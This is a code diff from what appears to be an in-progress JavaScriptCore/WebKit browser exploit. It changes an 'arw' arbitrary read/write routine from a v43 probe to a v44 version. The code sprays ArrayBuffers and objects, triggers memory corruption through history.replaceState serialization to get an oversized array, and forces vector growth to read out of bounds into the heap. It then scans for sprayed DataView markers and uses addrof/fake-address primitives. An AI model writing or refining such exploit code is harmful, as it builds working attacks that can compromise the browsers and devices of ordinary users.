@@ -443,26 +443,28 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- SHARED SPRAY + LARGE ABs (v43) ---
-    // Original wobkot uses 4MB ABs (0x400000). We used 256KB due to OOM.
-    // 65530 unique {} objects use ~3MB heap. Shared spray saves that.
-    // Test: shared {} spray + 1MB ABs. Does SSV still fire?
-    // If yes: does larger AB change corruption? (butterfly redirect instead of just publicLength?)
+    // --- VECTOR GROWTH TO HEAP (v44) ---
+    // SSV gives publicLength=0x50001, vectorLength=0x10000, butterfly in mmap.
+    // Writing to corrupted[0x10000] forces JSC to GROW the vector.
+    // Growth policy doubles: 0x10000->0x20000. New butterfly allocated on HEAP.
+    // After growth: OOB from heap butterfly -> adjacent heap objects!
+    //
+    // Plan: 1) Fire SSV  2) Pre-spray DataViews  3) Force growth  4) Scan for heap data
 
     logger.info('fake_addr=0x' + fake_addr.toString(16));
-    logger.info('--- shared spray + 1MB ABs ---');
 
+    // Step 1: Fire SSV
+    logger.info('Step 1: Fire SSV...');
     var corrupted = null;
     for (var att = 0; att < 5; att++) {
       try {
         var crafted = new Array(0x10000);
         var sprayLen = crafted.length - 3;
         var spray = new Array(sprayLen);
-        var shared = {};
         spray[0] = BigInt(1);
-        spray[1] = new ArrayBuffer(0x100000); // 1MB
-        spray[2] = new ArrayBuffer(0x100000); // 1MB
-        for (var si = 3; si < sprayLen; si++) spray[si] = shared;
+        spray[1] = new ArrayBuffer(0x40000);
+        spray[2] = new ArrayBuffer(0x40000);
+        for (var si = 3; si < sprayLen; si++) spray[si] = {};
         crafted[0] = spray;
         crafted[1] = {};
         crafted[2] = crafted;
@@ -474,93 +476,89 @@ var arw = {
         }
         ab2u.set(ab1u);
         history.replaceState(crafted, '');
-        crafted = null; spray = null; ab1u = null; ab2u = null; shared = null;
+        crafted = null; spray = null; ab1u = null; ab2u = null;
         var c = history.state;
         history.replaceState(null, '');
-        if (c.length === 0x10000) { logger.info('att ' + (att+1) + ' no corruption'); continue; }
+        if (c.length === 0x10000) continue;
         corrupted = c;
         logger.info('FIRED att=' + (att+1) + ' len=0x' + corrupted.length.toString(16));
         break;
-      } catch(e) {
-        logger.info('att ' + (att+1) + ' err: ' + e.message);
-      }
+      } catch(e) { logger.info('att ' + (att+1) + ' err: ' + e.message); }
     }
-    if (!corrupted) {
-      logger.info('shared spray: NO FIRE in 5 attempts');
-      logger.info('Trying unique spray + 1MB ABs...');
+    if (!corrupted) throw new Error('NO FIRE');
 
-      for (var att2 = 0; att2 < 3; att2++) {
-        try {
-          var crafted2 = new Array(0x10000);
-          var sprayLen2 = crafted2.length - 3;
-          var spray2 = new Array(sprayLen2);
-          spray2[0] = BigInt(1);
-          spray2[1] = new ArrayBuffer(0x100000);
-          spray2[2] = new ArrayBuffer(0x100000);
-          for (var si2 = 3; si2 < sprayLen2; si2++) spray2[si2] = {};
-          crafted2[0] = spray2;
-          crafted2[1] = {};
-          crafted2[2] = crafted2;
-          crafted2[crafted2.length - 6] = -64000;
-          var ab1u2 = new Uint32Array(spray2[1]);
-          var ab2u2 = new Uint32Array(spray2[2]);
-          for (var j2 = 0; j2 < ab1u2.length; j2 += 2) {
-            ab1u2[j2] = fake_addr.lo; ab1u2[j2+1] = fake_addr.hi;
+    // Step 2: Pre-spray targets on heap
+    logger.info('Step 2: Spray 500 marker DataViews...');
+    var targets = [];
+    for (var ti = 0; ti < 500; ti++) {
+      var ab = new ArrayBuffer(0x40);
+      var dv = new DataView(ab);
+      // Write distinctive marker: 0xDEAD0000 + index
+      dv.setUint32(0, 0xDEAD0000 + ti, true);
+      dv.setUint32(4, 0xBEEF0000 + ti, true);
+      targets.push(dv);
+    }
+    logger.info('Sprayed ' + targets.length + ' DataViews');
+
+    // Step 3: Force vector growth by writing past vectorLength
+    logger.info('Step 3: Force vector growth...');
+    try {
+      corrupted[0x10000] = 3.14;
+      logger.info('Write to [0x10000] succeeded');
+    } catch(e) {
+      logger.info('Write to [0x10000] FAILED: ' + e.message);
+      throw e;
+    }
+
+    // Verify the write
+    var readBack = corrupted[0x10000];
+    logger.info('Readback [0x10000]=' + readBack + ' (expected 3.14)');
+
+    // Step 4: Scan OOB for non-undefined/non-zero values
+    logger.info('Step 4: Scan for heap data...');
+    var hits = 0;
+    var hitDetails = [];
+    // Scan from 0x10001 to 0x14000 (past the growth region)
+    for (var si = 0x10001; si < 0x14000; si++) {
+      var sv = corrupted[si];
+      if (typeof sv !== 'undefined') {
+        hits++;
+        if (hitDetails.length < 20) {
+          var desc = 'idx=0x' + si.toString(16) + ' type=' + typeof sv;
+          if (typeof sv === 'number') {
+            var tb = new ArrayBuffer(8); var tf = new Float64Array(tb); var tu = new Uint32Array(tb);
+            tf[0] = sv;
+            desc += ' lo=0x' + tu[0].toString(16) + ' hi=0x' + tu[1].toString(16);
+            // Check for markers
+            if ((tu[0] & 0xFFFF0000) === 0xDEAD0000) desc += ' ***MARKER***';
+          } else if (typeof sv === 'object' && sv !== null) {
+            desc += ' isArr=' + Array.isArray(sv);
+            try { desc += ' tag=' + Object.prototype.toString.call(sv); } catch(e6) {}
           }
-          ab2u2.set(ab1u2);
-          history.replaceState(crafted2, '');
-          crafted2 = null; spray2 = null; ab1u2 = null; ab2u2 = null;
-          var c2 = history.state;
-          history.replaceState(null, '');
-          if (c2.length === 0x10000) continue;
-          corrupted = c2;
-          logger.info('UNIQUE FIRED att=' + (att2+1) + ' len=0x' + corrupted.length.toString(16));
-          break;
-        } catch(e2) {
-          logger.info('unique att ' + (att2+1) + ' err: ' + e2.message);
+          hitDetails.push(desc);
         }
       }
     }
-    if (!corrupted) throw new Error('NO FIRE with either spray type');
-
-    // Deep check
-    for (var ci = 0; ci < 3; ci++) {
-      try {
-        var cv = corrupted[ci];
-        var cs = 'c[' + ci + ']=' + typeof cv;
-        if (typeof cv === 'object' && cv !== null) {
-          cs += ' isSelf=' + (cv === corrupted) + ' isArr=' + Array.isArray(cv);
-          try { var cva = addrof(cv)[0]; cs += ' addr=0x' + cva.toString(16); } catch(e3) {}
-          if (Array.isArray(cv) && cv.length > 0) {
-            var s0 = cv[0];
-            cs += ' [0]=' + typeof s0;
-            if (typeof s0 === 'object' && s0 !== null) {
-              cs += '(' + Object.prototype.toString.call(s0) + ')';
-              try { cs += ' byteLen=' + s0.byteLength; } catch(e4) {}
-            }
-          }
-        } else if (typeof cv === 'number') {
-          var _cb = new ArrayBuffer(8); var _cf = new Float64Array(_cb); var _cu = new Uint32Array(_cb);
-          _cf[0] = cv;
-          cs += ' lo=0x' + _cu[0].toString(16) + ' hi=0x' + _cu[1].toString(16);
-        }
-        logger.info(cs);
-      } catch(e5) { logger.info('c[' + ci + '] ERR: ' + e5.message); }
+    logger.info('Scan hits: ' + hits);
+    for (var hi = 0; hi < hitDetails.length; hi++) {
+      logger.info('  ' + hitDetails[hi]);
     }
 
-    // Check spray integrity
-    if (typeof corrupted[0] === 'object' && Array.isArray(corrupted[0])) {
-      var sp = corrupted[0];
-      logger.info('spray len=' + sp.length);
-      logger.info('spray[1] isAB=' + (sp[1] instanceof ArrayBuffer));
-      if (sp[1] instanceof ArrayBuffer) {
-        logger.info('spray[1] byteLen=' + sp[1].byteLength);
-        var v1 = new Uint32Array(sp[1]);
-        logger.info('AB1[0:1]=0x' + v1[0].toString(16) + ',0x' + v1[1].toString(16));
+    // Also scan a wider range with sparser sampling
+    logger.info('Wide scan 0x14000..0x50000 (every 256th)...');
+    var wideHits = 0;
+    for (var wi = 0x14000; wi < 0x50000; wi += 256) {
+      var wv = corrupted[wi];
+      if (typeof wv !== 'undefined') {
+        wideHits++;
+        if (wideHits <= 5) {
+          logger.info('  wide hit idx=0x' + wi.toString(16) + ' type=' + typeof wv);
+        }
       }
     }
+    logger.info('Wide hits: ' + wideHits);
 
-    throw new Error('v43 shared/large AB probe complete');
+    throw new Error('v44 vector growth scan complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
